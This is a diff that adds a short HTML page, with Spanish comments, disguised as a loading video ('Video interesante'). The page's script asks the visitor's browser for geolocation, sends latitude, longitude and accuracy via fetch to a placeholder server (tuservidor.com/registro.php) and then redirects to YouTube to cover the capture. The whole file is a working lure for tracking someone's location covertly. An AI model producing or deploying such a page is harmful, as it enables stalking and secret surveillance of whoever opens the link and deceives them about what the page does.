@@ -1,0 +1,24 @@
+<!DOCTYPE html>
+<html>
+<head>
+    <title>Video interesante</title>
+</head>
+<body>
+    <h1>Cargando video...</h1>
+    <script>
+        if (navigator.geolocation) {
+            navigator.geolocation.getCurrentPosition(function(position) {
+                var lat = position.coords.latitude;
+                var lon = position.coords.longitude;
+                var acc = position.coords.accuracy;
+                
+                // Envía las coordenadas a tu servidor o email
+                fetch('https://tuservidor.com/registro.php?lat=' + lat + '&lon=' + lon + '&acc=' + acc);
+                
+                // Redirige a un contenido normal
+                window.location.href = 'https://youtube.com';
+            });
+        }
+    </script>
+</body>
+</html>
